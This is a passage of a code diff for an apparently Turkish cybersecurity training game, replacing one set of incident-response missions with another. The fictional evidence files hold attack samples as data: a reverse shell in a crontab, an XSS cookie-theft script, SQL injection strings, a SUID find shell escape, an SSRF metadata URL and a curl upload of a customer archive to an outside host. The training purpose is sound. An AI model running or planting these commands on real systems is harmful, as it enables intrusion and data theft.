-    ],
-    files: {
-      'crontab.bak':
-        '0 2 * * * /usr/local/bin/logrotate.sh\n*/5 * * * * root /bin/bash -c "bash -i >& /dev/tcp/194.26.135.211/4444 0>&1"\n30 4 * * * /usr/bin/certbot renew',
+    missionId: 'M08',
+    order: 8,
+    missionClass: 'MalwareIoCMission',
+    missionName: 'Zararlı Yazılım IoC Avı',
+    description:
+      'EDR sistemi kritik bir sunucuda bilinen bir Linux truva atı imzası bildirdi.',
+    objective:
+      'find veya grep kullanarak EDR loglarında zararlı yazılımın tam imzasını tespit et.',
+    hint: 'find edr veya cat /var/log/edr.log yazarak tehdit imzasını görüntüle.',
+    difficulty: 3,
+    rewardXp: 300,
+    rewardScore: 190,
+    rewardItem: 'IoC İstihbarat Akışı',
+    scenarioData: {
+      startPath: ['home', 'analist'],
+      fileTree: {
+        '/': {
+          home: {
+            analist: {
+              'brief.txt': 'EDR kayıtları /var/log altında saklanıyor. Kritik imza adını raporla.',
+            },
+          },
+          var: {
+            log: {
+              'edr.log': [
+                '[INFO] 11:02:11 sensor=web-01 status=healthy',
+                '[WARN] 11:04:33 sensor=app-02 unsigned binary /tmp/.kworker',
+                '[CRIT] 11:04:40 sensor=app-02 SIGNATURE MATCH: Trojan.Linux.Agent.X',
+              ].join('\n'),
+            },
+          },
+        },
+      },
+      solution: {},
     },
-    whoisInfo: '194.26.135.211 · Bilinen Komuta Kontrol (C2) Altyapısı',
-    objectives: [
-      {
-        id: 'm8_ps',
-        phase: 'Keşif',
-        label: 'Çalışan süreçleri (ps) listeleyerek aktif ters kabuk PID numarasını bul',
-        hint: 'ps',
-        acceptedCommands: ['ps', 'netstat'],
-      },
-      {
-        id: 'm8_cron',
-        phase: 'Analiz',
-        label: 'crontab.bak dosyasını okuyarak kalıcılık girişini doğrula',
-        hint: 'cat crontab.bak',
-        acceptedCommands: ['cat crontab.bak'],
-      },
-      {
-        id: 'm8_kill',
-        phase: 'Müdahale',
-        label: 'Aktif ters kabuk sürecini (PID 9912) sonlandır',
-        hint: 'kill 9912',
-        acceptedCommands: ['kill 9912'],
-      },
-      {
-        id: 'm8_patch',
-        phase: 'Müdahale',
-        label: 'Zararlı cron görevini temizle (patch crontab) ve C2 çıkışını kes',
-        hint: 'patch crontab',
-        acceptedCommands: ['patch crontab', 'patch cron'],
-      },
-    ],
-    traps: [
-      {
-        matchPatterns: ['kill 1120', 'close-port 443'],
-        damage: 20,
-        reason: 'Üretim Apache web servisini kapattın (-20% Bütünlük).',
-      },
-    ],
   },
   {
-    id: 9,
-    code: 'OP-09',
-    chapter: 2,
-    chapterTitle: 'Bölüm 2: Kayıt Analizi ve Sızma Tespiti',
-    title: 'DNS Tüneli ile Veri Sızdırma',
-    role: 'Savunma (Blue Team)',
-    category: 'Kayıt Analizi',
-    difficulty: 'Orta',
-    xpReward: 195,
-    estimatedMinutes: 5,
-    briefing:
-      'İç ağdaki bir makine gizli verileri HEX kodlu DNS TXT sorgularıyla dışarı sızdırıyor. DNS kayıtlarını oku, sızdırılan veriyi çöz, sızdıran makineyi izole et ve alan adını sinkhole et.',
-    targetHost: 'dlp-sensor-01.corp.local',
-    targetIp: '10.132.6.9',
-    attackerIp: '10.132.15.42',
-    threatLabel: 'DNS TXT Exfiltration -> exfil-drop.net',
-    ports: [{ port: 53, service: 'dns', state: 'open', banner: 'Corporate DNS Forwarder' }],
-    processes: [
-      { pid: 4108, user: 'sensor', name: 'zeek-dlp', detail: 'Ağ veri sızıntı sensörü' },
-    ],
-    files: {
-      'dns_queries.log':
-        '14:22:01 SRC=10.132.15.42 Q=5345435245545f4b4559.exfil-drop.net TYPE=TXT\n14:22:02 SRC=10.132.15.42 Q=4d5553544552495f4442.exfil-drop.net TYPE=TXT',
+    missionId: 'M09',
+    order: 9,
+    missionClass: 'LateralMovementMission',
+    missionName: 'Yanal Hareketi Durdurma',
+    description:
+      'Ele geçirilmiş bir iç ağ istemcisinden SMB üzerinden diğer sunuculara yayılma girişimi görülüyor.',
+    objective:
+      'netstat veya lateral.log ile yanal hareket yapan kaynağı tespit edip block komutuyla izole et.',
+    hint: 'netstat komutunu çalıştır, ardından block 172.16.9.9 ile iç kaynağı engelle.',
+    difficulty: 3,
+    rewardXp: 350,
+    rewardScore: 200,
+    rewardItem: 'Ağ İzolasyon Anahtarı',
+    scenarioData: {
+      startPath: ['var', 'log'],
+      fileTree: {
+        '/': {
+          var: {
+            log: {
+              'lateral.log': [
+                '12:14:02 SMB SCAN 172.16.9.9 -> 172.16.1.10:445 (DENIED)',
+                '12:14:04 SMB SCAN 172.16.9.9 -> 172.16.1.11:445 (DENIED)',
+                '12:14:05 SMB EXEC 172.16.9.9 -> 172.16.1.15:445 (SUCCESS - psexec)',
+              ].join('\n'),
+            },
+          },
+        },
+      },
+      connections: [
+        'TCP ESTABLISHED 172.16.1.15:445  <- 172.16.9.9:51822   smb-relay',
+        'TCP LISTEN      0.0.0.0:22       <- 0.0.0.0:0          sshd',
+      ],
+      solution: {
+        blocked: ['172.16.9.9'],
+      },
     },
-    whoisInfo: 'exfil-drop.net · Yetkisiz TXT Veri Çıkarma Alan Adı',
-    decryptedMessage: 'HEX ÇÖZÜMLENDİ -> "SECRET_KEY | MUSTERI_DB"',
-    objectives: [
-      {
-        id: 'm9_cat',
-        phase: 'Keşif',
-        label: 'dns_queries.log dosyasını incele',
-        hint: 'cat dns_queries.log',
-        acceptedCommands: ['cat dns_queries.log'],
-      },
-      {
-        id: 'm9_dec',
-        phase: 'Analiz',
-        label: 'Sızdırılan hex yükünü decrypt komutuyla çöz',
-        hint: 'decrypt dns_queries.log',
-        acceptedCommands: ['decrypt', 'decrypt dns_queries.log'],
-      },
-      {
-        id: 'm9_iso',
-        phase: 'Müdahale',
-        label: 'Veri sızdıran iç makineyi (10.132.15.42) izole et',
-        hint: 'isolate 10.132.15.42',
-        acceptedCommands: ['isolate 10.132.15.42'],
-      },
-      {
-        id: 'm9_sink',
-        phase: 'Müdahale',
-        label: 'exfil-drop.net alan adını DNS sinkhole ile engelle',
-        hint: 'sinkhole exfil-drop.net',
-        acceptedCommands: ['sinkhole exfil-drop.net', 'block exfil-drop.net'],
-      },
-    ],
-    traps: [
-      {
-        matchPatterns: ['kill 4108', 'close-port 53'],
-        damage: 20,
-        reason: 'DLP sensörünü veya kurumsal DNS çözümleyicisini kapattın (-20% Bütünlük).',
-      },
-    ],
   },
   {
-    id: 10,
-    code: 'OP-10',
-    chapter: 2,
-    chapterTitle: 'Bölüm 2: Kayıt Analizi ve Sızma Tespiti',
-    title: 'SUID Yetki Yükseltme (Privilege Escalation)',
-    role: 'Sızma Testi (Red Team)',
-    category: 'Kayıt Analizi',
-    difficulty: 'İleri',
-    xpReward: 210,
-    estimatedMinutes: 5,
-    briefing:
-      'Geliştirme sunucusunda yetki yükseltme denetimi yapıyorsun. SUID ikili dosyalarını incele, zafiyetli `find` aracının sömürülebilirliğini doğrula (`exploit suid`), ardından SUID bitini kapatarak sistemi sertleştir.',
-    targetHost: 'dev-build-04.corp.local',
-    targetIp: '10.132.9.40',
-    attackerIp: '10.132.9.108',
-    threatLabel: 'Hatalı SUID Biti (/usr/bin/find) · Root Riski',
-    ports: [{ port: 22, service: 'ssh', state: 'open', banner: 'OpenSSH 9.0' }],
-    processes: [
-      { pid: 6155, user: 'dev_intern', name: '/bin/sh', suspicious: true, detail: 'SUID find üzerinden açılmış root kabuğu' },
-    ],
-    files: {
-      'suid_audit.txt':
-        '-rwsr-xr-x 1 root root /usr/bin/passwd\n-rwsr-xr-x 1 root root /usr/bin/find  <-- ZAFİYETLİ SUID',
-      'sudo.log':
-        '16:40:12 dev_intern : USER=root ; COMMAND=/usr/bin/find . -exec /bin/sh \\;',
+    missionId: 'M10',
+    order: 10,
+    missionClass: 'C2TakedownMission',
+    missionName: 'C2 Sunucusunu Kesme',
+    description:
+      'Çalışan zararlı ajan dış bir Komuta-Kontrol (C2) sunucusuna düzenli sinyal gönderiyor.',
+    objective:
+      'netstat ve whois ile C2 sunucu IP adresini doğrula ve block komutuyla bağlantıyı kes.',
+    hint: 'netstat ile dış bağlantıyı bul, whois 91.198.174.192 ile doğrula ve block 91.198.174.192 çalıştır.',
+    difficulty: 3,
+    rewardXp: 400,
+    rewardScore: 220,
+    rewardItem: 'Temel SOC Sertifikası',
+    scenarioData: {
+      startPath: ['home', 'analist'],
+      fileTree: {
+        '/': {
+          home: {
+            analist: {
+              'beacon_alert.txt':
+                'Her 30 saniyede bir şüpheli şifreli HTTPS beacon çıkışı saptandı. netstat çıktısını incele.',
+            },
+          },
+        },
+      },
+      connections: [
+        'TCP ESTABLISHED 10.0.4.12:49210  -> 91.198.174.192:443  beacon_svc',
+        'TCP ESTABLISHED 10.0.4.12:51200  -> 10.0.0.2:53         dns-client',
+      ],
+      whois: {
+        '91.198.174.192': 'AS200130 — Bilinen Zararlı C2 Altyapısı (Yüksek Risk)',
+      },
+      solution: {
+        blocked: ['91.198.174.192'],
+      },
     },
-    whoisInfo: '10.132.9.40 · Geliştirme Sunucusu · GTFOBins SUID Denetimi',
-    objectives: [
-      {
-        id: 'm10_cat',
-        phase: 'Keşif',
-        label: 'suid_audit.txt dosyasını inceleyerek zafiyetli ikili dosyayı bul',
-        hint: 'cat suid_audit.txt',
-        acceptedCommands: ['cat suid_audit.txt', 'cat sudo.log'],
-      },
-      {
-        id: 'm10_exploit',
-        phase: 'Sızma',
-        label: 'Zafiyeti doğrulamak için kontrollü SUID sömürü testi çalıştır',
-        hint: 'exploit suid',
-        acceptedCommands: ['exploit suid', 'exploit /usr/bin/find', 'exploit find'],
-      },
-      {
-        id: 'm10_patch',
-        phase: 'Müdahale',
-        label: '/usr/bin/find üzerindeki hatalı SUID bitini kaldır (patch suid)',
-        hint: 'patch suid',
-        acceptedCommands: ['patch suid', 'patch /usr/bin/find', 'chmod-suid /usr/bin/find'],
-      },
-      {
-        id: 'm10_revoke',
-        phase: 'Müdahale',
-        label: 'dev_intern hesabının yükseltilmiş yetkisini geri al',
-        hint: 'revoke dev_intern',
-        acceptedCommands: ['revoke dev_intern', 'kill 6155'],
-      },
-    ],
-    traps: [
-      {
-        matchPatterns: ['patch /usr/bin/passwd'],
-        damage: 15,
-        reason: '/usr/bin/passwd sistem kullanıcılarının parola değiştirmesi için gereklidir (-15% Bütünlük).',
-      },
-    ],
   },
   {
-    id: 11,
-    code: 'OP-11',
-    chapter: 3,
-    chapterTitle: 'Bölüm 3: Uygulama ve API Güvenliği',
-    title: 'SQL Enjeksiyonu (SQLi) Test ve Yama',
-    role: 'Savunma (Blue Team)',
-    category: 'Uygulama Güvenliği',
-    difficulty: 'Orta',
-    xpReward: 205,
-    estimatedMinutes: 5,
-    briefing:
-      'Müşteri portalının `/api/login` uç noktası otomatik SQLMap taraması altında. Erişim ve SQL dosyalarını incele, saldırgan IP adresini engelle ve Prepared Statements yamasını uygula.',
-    targetHost: 'app-portal-01.corp.local',
-    targetIp: '10.132.2.15',
-    attackerIp: '103.42.91.17',
-    threatLabel: 'Aktif SQLi (OR 1=1 / UNION SELECT)',
-    ports: [{ port: 443, service: 'https', state: 'vulnerable', banner: 'Express API (WAF Yok)' }],
-    processes: [
-      { pid: 2800, user: 'node', name: 'portal-api', detail: 'Müşteri giriş API servisi' },
-    ],
-    files: {
-      'access.log':
-        '103.42.91.17 POST /api/login user="admin\' OR 1=1--" -> 200 OK\n103.42.91.17 GET /api/orders?id=1 UNION SELECT username,password_hash FROM users--',
-      'login_handler.sql':
-        "SELECT * FROM users WHERE username = '${req.body.user}' AND pass = '${req.body.pass}';",
+    missionId: 'M11',
+    order: 11,
+    missionClass: 'TopAttackerMission',
+    missionName: 'Log Havuzunda Saldırgan Avı',
+    description:
+      'Web güvenlik duvarı erişim günlüğünde yüzlerce istek arasından en yoğun saldıran tekil IP adresini bul.',
+    objective:
+      'Boru hattı (cut, sort, uniq -c, sort -nr) kullanarak en çok istek gönderen saldırgan IP’yi bul ve engelle.',
+    hint: 'cut -d" " -f1 access.log | sort | uniq -c | sort -nr | head -1 çalıştırıp çıkan IP’yi block et.',
+    difficulty: 3,
+    rewardXp: 450,
+    rewardScore: 240,
+    rewardItem: 'SIEM Boru Hattı Aracı',
+    scenarioData: {
+      startPath: ['var', 'log', 'nginx'],
+      fileTree: {
+        '/': {
+          var: {
+            log: {
+              nginx: {
+                'access.log': [
+                  '10.0.0.14 GET /health 200',
+                  '203.0.113.77 POST /login 401',
+                  '192.0.2.19 GET /index.html 200',
+                  '203.0.113.77 POST /login 401',
+                  '203.0.113.77 POST /admin 403',
+                  '198.51.100.8 GET /robots.txt 200',
+                  '203.0.113.77 POST /login 401',
+                  '203.0.113.77 POST /wp-login.php 404',
+                  '10.0.0.14 GET /health 200',
+                  '203.0.113.77 POST /login 401',
+                  '192.0.2.19 GET /about 200',
+                  '203.0.113.77 POST /api/token 401',
+                ].join('\n'),
+              },
+            },
+          },
+        },
+      },
+      whois: {
+        '203.0.113.77': 'AS64512 — Dağıtık Botnet Düğümü',
+      },
+      solution: {
+        blocked: ['203.0.113.77'],
+      },
     },
-    whoisInfo: '103.42.91.17 · Otomatik SQLMap Tarama İmzası',
-    objectives: [
-      {
-        id: 'm11_log',
-        phase: 'Keşif',
-        label: 'access.log dosyasındaki SQL enjeksiyonu isteklerini incele',
-        hint: 'cat access.log',
-        acceptedCommands: ['cat access.log', 'grep union access.log'],
-      },
-      {
-        id: 'm11_sql',
-        phase: 'Analiz',
-        label: 'login_handler.sql dosyasındaki parametresiz sorguyu doğrula',
-        hint: 'cat login_handler.sql',
-        acceptedCommands: ['cat login_handler.sql'],
-      },
-      {
-        id: 'm11_block',
-        phase: 'Müdahale',
-        label: 'SQLMap kaynağını (103.42.91.17) güvenlik duvarında blokla',
-        hint: 'ufw deny 103.42.91.17',
-        acceptedCommands: ['ufw deny 103.42.91.17', 'firewall block 103.42.91.17', 'block 103.42.91.17'],
-      },
-      {
-        id: 'm11_patch',
-        phase: 'Müdahale',
-        label: 'Parametreli sorgu (Prepared Statement) yamasını devreye al',
-        hint: 'patch sqli',
-        acceptedCommands: ['patch sqli', 'patch login_handler.sql', 'patch sql'],
-      },
-    ],
-    traps: [
-      {
-        matchPatterns: ['kill 2800', 'close-port 443'],
-        damage: 20,
-        reason: 'Müşteri portalını tamamen kapattın; bunun yerine saldırganı engelleyip sorguyu yamalamalısın (-20% Bütünlük).',
-      },
-    ],
   },
   {
-    id: 12,
-    code: 'OP-12',
-    chapter: 3,
-    chapterTitle: 'Bölüm 3: Uygulama ve API Güvenliği',
-    title: 'Kalıcı XSS ve Oturum Çerez Hırsızlığı',
-    role: 'Savunma (Blue Team)',
-    category: 'Uygulama Güvenliği',
-    difficulty: 'Orta',
-    xpReward: 205,
-    estimatedMinutes: 5,
-    briefing:
-      'Destek panelindeki bir talep yöneticilerin oturum çerezlerini dış sunucuya aktarıyor. Talep HTML içeriğini ve HTTP başlıklarını incele, toplama alan adını sinkhole et ve CSP + HttpOnly yamasını uygula.',
-    targetHost: 'support-web-01.corp.local',
-    targetIp: '10.132.2.28',
-    attackerIp: '172.67.190.12',
-    threatLabel: 'Stored XSS -> cdn-stat.bad',
-    ports: [{ port: 443, service: 'https', state: 'vulnerable', banner: 'CSP ve HttpOnly Eksik' }],
-    processes: [
-      { pid: 3420, user: 'node', name: 'support-web', detail: 'Destek talep web uygulaması' },
-    ],
-    files: {
-      'ticket_982.html':
-        'Merhaba, faturam görünmüyor.<script>fetch("https://cdn-stat.bad/c?d="+document.cookie)</script>',
-      'headers.txt':
-        'Set-Cookie: session_id=eyJ...; Path=/ (HttpOnly YOK)\nContent-Security-Policy: (TANIMLI DEGIL)',
+    missionId: 'M12',
+    order: 12,
+    missionClass: 'ExfiltrationMission',
+    missionName: 'Veri Sızdırmayı Durdurma',
+    description:
+      'İç ağdan dış bir IP adresine aktif olarak büyük hacimli arşiv dosyası gönderiliyor.',
+    objective:
+      'ps ve netstat ile veri sızdıran süreci sonlandır (kill) ve hedef IP adresini engelle (block).',
+    hint: 'kill 4412 ve block 198.51.100.42 komutlarını çalıştır.',
+    difficulty: 4,
+    rewardXp: 500,
+    rewardScore: 260,
+    rewardItem: 'DLP Müdahale Kalkanı',
+    scenarioData: {
+      startPath: ['home', 'analist'],
+      fileTree: {
+        '/': {
+          home: {
+            analist: {
+              'dlp_alert.txt':
+                'UYARI: /backup/customers.tar.gz dışa aktarılıyor! Hem süreci öldür hem hedef IP’yi engelle.',
+            },
+          },
+        },
+      },
+      processes: {
+        '102': { user: 'root', cmd: '/usr/sbin/sshd -D' },
+        '2840': { user: 'postgres', cmd: '/usr/lib/postgresql/15/bin/postgres' },
+        '4412': {
+          user: 'www-data',
+          cmd: 'curl -T /backup/customers.tar.gz http://198.51.100.42:9000/upload',
+        },
+      },
+      connections: [
+        'TCP ESTABLISHED 10.0.5.22:55120 -> 198.51.100.42:9000  curl (PID 4412)',
+      ],
+      solution: {
+        killed: ['4412'],
+        blocked: ['198.51.100.42'],
+      },
     },
-    whoisInfo: 'cdn-stat.bad · 172.67.190.12 · Çerez Toplama Uç Noktası',
-    objectives: [
-      {
-        id: 'm12_ticket',
-        phase: 'Keşif',
-        label: 'ticket_982.html dosyasındaki zararlı script yükünü incele',
-        hint: 'cat ticket_982.html',
-        acceptedCommands: ['cat ticket_982.html'],
-      },
-      {
-        id: 'm12_headers',
-        phase: 'Analiz',
-        label: 'headers.txt dosyasındaki eksik güvenlik başlıklarını gör',
-        hint: 'cat headers.txt',
-        acceptedCommands: ['cat headers.txt'],
-      },
-      {
-        id: 'm12_sink',
-        phase: 'Müdahale',
-        label: 'Çerez toplayan cdn-stat.bad alan adını sinkhole et',
-        hint: 'sinkhole cdn-stat.bad',
-        acceptedCommands: ['sinkhole cdn-stat.bad', 'ufw deny 172.67.190.12', 'block cdn-stat.bad'],
-      },
-      {
-        id: 'm12_patch',
-        phase: 'Müdahale',
-        label: 'HTML sanitizasyonu, CSP ve HttpOnly yamasını uygula',
-        hint: 'patch xss',
-        acceptedCommands: ['patch xss', 'patch csp', 'patch headers'],
-      },
-    ],
-    traps: [
-      {
-        matchPatterns: ['kill 3420'],
-        damage: 20,
-        reason: 'Destek portalını kapatmak yerine zararlı alan adını kesip XSS/CSP yaması uygulamalısın (-20% Bütünlük).',
-      },
-    ],
   },
   {
-    id: 13,
-    code: 'OP-13',
-    chapter: 3,
-    chapterTitle: 'Bölüm 3: Uygulama ve API Güvenliği',
-    title: 'API Anahtarı Sızıntısı ve IDOR Koruması',
-    role: 'Savunma (Blue Team)',
-    category: 'Uygulama Güvenliği',
-    difficulty: 'Orta',
-    xpReward: 215,
-    estimatedMinutes: 5,
-    briefing:
-      'Mobil uygulamada sızan bir API anahtarı ve `/api/v1/invoices/{id}` uç noktasında yetkisiz sıralı veri çekimi tespit edildi. Logları incele, sızan anahtarı iptal et, bot IP adresini engelle ve IDOR yetki kontrolünü yamala.',
-    targetHost: 'api-gw-02.corp.local',
-    targetIp: '10.132.2.44',
-    attackerIp: '89.248.165.112',
-    threatLabel: 'IDOR Veri Taraması + Sızan sk_live Anahtarı',
-    ports: [{ port: 443, service: 'https', state: 'vulnerable', banner: 'REST API Gateway' }],
-    processes: [
-      { pid: 4901, user: 'api', name: 'gateway-svc', detail: 'Fatura API Ağ Geçidi' },
-    ],
-    files: {
-      'api_audit.log':
-        '89.248.165.112 user_id=1042 GET /api/v1/invoices/1001 -> 200 OK (Sahibi: 1001!)\n89.248.165.112 user_id=1042 GET /api/v1/invoices/1002 -> 200 OK (Sahibi: 1002!)',
-      'env_leak.txt': 'INTERNAL_ADMIN_KEY=sk_live_99182_CORP_LEAKED',
+    missionId: 'M13',
+    order: 13,
+    missionClass: 'LayeredEncodingMission',
+    missionName: 'Katmanlı Şifre Çözme',
+    description:
+      'Saldırgan C2 adresini Hex → Base64 → ROT13 olmak üzere üç katmanlı gizleme ile saklamış.',
+    objective:
+      'Boru hattıyla secret.hex dosyasını çözerek gerçek C2 IP adresini bul ve engelle.',
+    hint: 'cat secret.hex | hex | decode | rot13 komutunu çalıştır, çıkan IP’yi block et.',
+    difficulty: 4,
+    rewardXp: 550,
+    rewardScore: 280,
+    rewardItem: 'Kripto Analiz Modülü',
+    scenarioData: {
+      startPath: ['tmp', 'malware'],
+      fileTree: {
+        '/': {
+          tmp: {
+            malware: {
+              'secret.hex': '554449394d5467314c6a45354f5334784d4467754e54553d',
+              'analyst_note.txt': 'İpucu sırası: hex -> Base64 decode -> rot13',
+            },
+          },
+        },
+      },
+      solution: {
+        blocked: ['185.199.108.55'],
+      },
     },
-    whoisInfo: '89.248.165.112 · Otomatik Sıralı ID Tarama Botu',
-    objectives: [
-      {
-        id: 'm13_log',
-        phase: 'Keşif',
-        label: 'api_audit.log ve env_leak.txt dosyalarını incele',
-        hint: 'cat api_audit.log',
-        acceptedCommands: ['cat api_audit.log', 'cat env_leak.txt'],
-      },
-      {
-        id: 'm13_revoke',
-        phase: 'Müdahale',
-        label: 'Sızan API anahtarını (sk_live_99182_CORP_LEAKED) derhal iptal et',
-        hint: 'revoke sk_live_99182_CORP_LEAKED',
-        acceptedCommands: ['revoke sk_live_99182_corp_leaked', 'revoke api_key', 'revoke admin_key'],
-      },
-      {
-        id: 'm13_block',
-        phase: 'Müdahale',
-        label: 'Tarama botunun IP adresini (89.248.165.112) engelle',
-        hint: 'ufw deny 89.248.165.112',
-        acceptedCommands: ['ufw deny 89.248.165.112', 'firewall block 89.248.165.112', 'block 89.248.165.112'],
-      },
-      {
-        id: 'm13_patch',
-        phase: 'Müdahale',
-        label: 'Sunucu tarafı sahiplik kontrolü yamasını uygula',
-        hint: 'patch idor',
-        acceptedCommands: ['patch idor', 'patch api'],
-      },
-    ],
-    traps: [
-      {
-        matchPatterns: ['kill 4901'],
-        damage: 20,
-        reason: 'API Gateway servisini kapattın! Mobil uygulama çevrimdışı kaldı (-20% Bütünlük).',
-      },
-    ],
   },
   {
-    id: 14,
-    code: 'OP-14',
-    chapter: 3,
-    chapterTitle: 'Bölüm 3: Uygulama ve API Güvenliği',
-    title: 'JWT alg:none Sahteciliği Denetimi',
-    role: 'Sızma Testi (Red Team)',
-    category: 'Uygulama Güvenliği',
-    difficulty: 'İleri',
-    xpReward: 220,
-    estimatedMinutes: 5,
-    briefing:
-      'Kimlik doğrulama servisinde imzasız (`alg: none`) JWT kabul edildiği şüphesi var. Örnek token ve konfigürasyonu incele, token içeriğini çöz, kontrollü `exploit jwt` testiyle açığı kanıtla ve doğrulama yamasını uygula.',
-    targetHost: 'auth-svc-01.corp.local',
-    targetIp: '10.132.2.90',
-    attackerIp: '141.98.10.22',
-    threatLabel: 'JWT alg:none + Zayıf Secret',
-    ports: [{ port: 443, service: 'https', state: 'vulnerable', banner: 'Auth Service v2.1' }],
-    processes: [
-      { pid: 5110, user: 'auth', name: 'auth-daemon', detail: 'JWT doğrulama mikroservisi' },
-    ],
-    files: {
-      'jwt_sample.txt':
-        'Header: {"alg": "none", "typ": "JWT"}\nPayload: {"sub": "user_77", "role": "admin"}\nSignature: (BOS)',
-      'auth_config.json': '{"allowUnsignedJwt": true, "passwordHash": "md5", "jwtSecret": "secret123"}',
+    missionId: 'M14',
+    order: 14,
+    missionClass: 'FileIntegrityMission',
+    missionName: 'Dosya Bütünlüğü Doğrulama',
+    description:
+      'İkili dosyaların SHA-256 özetleri manifest.sha256 ile karşılaştırıldığında bir dosya değiştirilmiş olabilir.',
+    objective:
+      'sha256 ile /usr/local/bin altındaki dosyaları manifest ile karşılaştır ve bozulmuş dosyayı karantinaya al.',
+    hint: 'sha256 /usr/local/bin/sshd_helper ile manifest.sha256 dosyasını karşılaştır, sonra quarantine /usr/local/bin/sshd_helper yaz.',
+    difficulty: 4,
+    rewardXp: 600,
+    rewardScore: 300,
+    rewardItem: 'FIM Bütünlük Denetçisi',
+    scenarioData: {
+      startPath: ['usr', 'local', 'bin'],
+      fileTree: {
+        '/': {
+          usr: {
+            local: {
+              bin: {
+                'manifest.sha256': [
+                  'e29dc93259e0640abf8b64443049ffc11b9be69e74efe9f94e3da07cb3984ba6  /usr/local/bin/sshd_helper',
+                  '087ef0e3036fcb1d113caa857fa86744a2858a01c300e2a9d8d27adb30248f68  /usr/local/bin/healthd',
+                ].join('\n'),
+                sshd_helper: 'ELF64::sshd_helper::BACKDOOR_PATCHED_0xDEAD',
+                healthd: 'ELF64::healthd::v4.1::verified-signature',
+              },
+            },
+          },
+        },
+      },
+      solution: {
+        quarantined: ['/usr/local/bin/sshd_helper'],
+      },
     },
-    whoisInfo: '141.98.10.22 · JWT Manipülasyon İsteği Kaynağı',
-    decryptedMessage: 'JWT ÇÖZÜMLENDİ -> {"sub":"user_77","role":"admin","alg":"none"} (İMZASIZ!)',
-    objectives: [
-      {
-        id: 'm14_cat',
-        phase: 'Keşif',
-        label: 'auth_config.json dosyasını inceleyerek güvensiz ayarları tespit et',
-        hint: 'cat auth_config.json',
-        acceptedCommands: ['cat auth_config.json', 'cat jwt_sample.txt'],
-      },
-      {
-        id: 'm14_dec',
-        phase: 'Analiz',
-        label: 'JWT yükünü decrypt komutuyla çözümle',
-        hint: 'decrypt jwt_sample.txt',
-        acceptedCommands: ['decrypt', 'decrypt jwt_sample.txt'],
-      },
-      {
-        id: 'm14_exp',
-        phase: 'Sızma',
-        label: 'alg:none açığını doğrulamak için kontrollü exploit jwt testi yap',
-        hint: 'exploit jwt',
-        acceptedCommands: ['exploit jwt', 'exploit auth'],
-      },
-      {
-        id: 'm14_patch',
-        phase: 'Müdahale',
-        label: 'İmzasız JWT kabulünü reddet ve güçlü imza yamasını uygula',
-        hint: 'patch jwt',
-        acceptedCommands: ['patch jwt', 'patch auth'],
-      },
-    ],
-    traps: [
-      {
-        matchPatterns: ['kill 5110'],
-        damage: 20,
-        reason: 'Kimlik doğrulama servisini durdurmak tüm kullanıcı oturumlarını çökertir (-20% Bütünlük).',
-      },
-    ],
   },
   {
-    id: 15,
-    code: 'OP-15',
-    chapter: 3,
-    chapterTitle: 'Bölüm 3: Uygulama ve API Güvenliği',
-    title: 'Bulut Metadata SSRF Saldırısı',
-    role: 'Savunma (Blue Team)',
-    category: 'Uygulama Güvenliği',
-    difficulty: 'İleri',
-    xpReward: 230,
-    estimatedMinutes: 6,
-    briefing:
-      'Belge önizleme servisi üzerinden bulut metadata adresine (`169.254.169.254`) SSRF erişimi yapılarak geçici IAM anahtarı sızdırıldı. Kayıtları oku, sızan IAM tokenını iptal et, saldırganı engelle ve IMDSv2 + SSRF yamasını uygula.',
-    targetHost: 'preview-worker-01.corp.local',
-    targetIp: '10.132.5.12',
-    attackerIp: '77.247.181.163',
-    threatLabel: 'SSRF -> 169.254.169.254 (IMDSv1 Sızıntısı)',
-    ports: [{ port: 8080, service: 'http-proxy', state: 'vulnerable', banner: 'URL Fetcher Service' }],
-    processes: [
-      { pid: 6200, user: 'worker', name: 'url-fetcher', detail: 'Belge önizleme indirici' },
-    ],
-    files: {
-      'ssrf.log':
-        '77.247.181.163 GET /preview?url=http://169.254.169.254/latest/meta-data/iam/ -> 200 OK\nLEAKED_TOKEN: iam_temp_token_8841',
-      'fetcher.cfg': 'allow_private_ips=true\nimds_version=v1',
+    missionId: 'M15',
+    order: 15,
+    missionClass: 'TimelineForensicsMission',
+    missionName: 'Adli Zaman Çizelgesi Analizi',
+    description:
+      'Farklı kaynaklardan toplanan olay kayıtlarında ilk sızma anını kesin olarak belirle.',
+    objective:
+      'timeline.log dosyasını inceleyip saldırganın ilk başarılı erişim saatini (SS:DD:SN) submit ile raporla.',
+    hint: 'grep SUCCESS timeline.log veya cat timeline.log çalıştır, ardından submit 14:22:09 yaz.',
+    difficulty: 4,
+    rewardXp: 650,
+    rewardScore: 320,
+    rewardItem: 'Zaman Çizelgesi Kronometresi',
+    scenarioData: {
+      startPath: ['var', 'forensics'],
+      fileTree: {
+        '/': {
+          var: {
+            forensics: {
+              'timeline.log': [
+                '14:19:41 [IDS]  PORT_SCAN from 89.248.167.131',
+                '14:20:55 [AUTH] FAILED ssh login root from 89.248.167.131',
+                '14:22:09 [AUTH] SUCCESS ssh login backup from 89.248.167.131 (İLK İHLAL)',
+                '14:23:18 [SYS]  crontab modified by backup',
+                '14:25:04 [NET]  reverse shell initiated to 89.248.167.131:4444',
+              ].join('\n'),
+            },
+          },
+        },
+      },
+      solution: {
+        answer: '14:22:09',
+      },
     },
-    whoisInfo: '77.247.181.163 · Bulut Metadata (IMDSv1) Sömürü Kaynağı',
-    objectives: [
-      {
-        id: 'm15_log',
-        phase: 'Keşif',
-        label: 'ssrf.log kayıtlarını inceleyerek sızan IAM tokenını bul',
-        hint: 'cat ssrf.log',
-        acceptedCommands: ['cat ssrf.log', 'cat fetcher.cfg'],
-      },
-      {
-        id: 'm15_revoke',
-        phase: 'Müdahale',
-        label: 'Sızan geçici IAM anahtarını (iam_temp_token_8841) iptal et',
-        hint: 'revoke iam_temp_token_8841',
-        acceptedCommands: ['revoke iam_temp_token_8841', 'revoke iam'],
-      },
-      {
-        id: 'm15_block',
-        phase: 'Müdahale',
-        label: 'Saldırgan IP adresini (77.247.181.163) engelle',
-        hint: 'ufw deny 77.247.181.163',
-        acceptedCommands: ['ufw deny 77.247.181.163', 'firewall block 77.247.181.163', 'block 77.247.181.163'],
-      },
-      {
-        id: 'm15_patch',
-        phase: 'Müdahale',
-        label: 'Özel IP aralığı engellemesi ve IMDSv2 yamasını uygula',
-        hint: 'patch ssrf',
-        acceptedCommands: ['patch ssrf', 'patch imdsv2'],
-      },
-    ],
-    traps: [
-      {
-        matchPatterns: ['isolate 10.132.5.12'],
-        damage: 15,
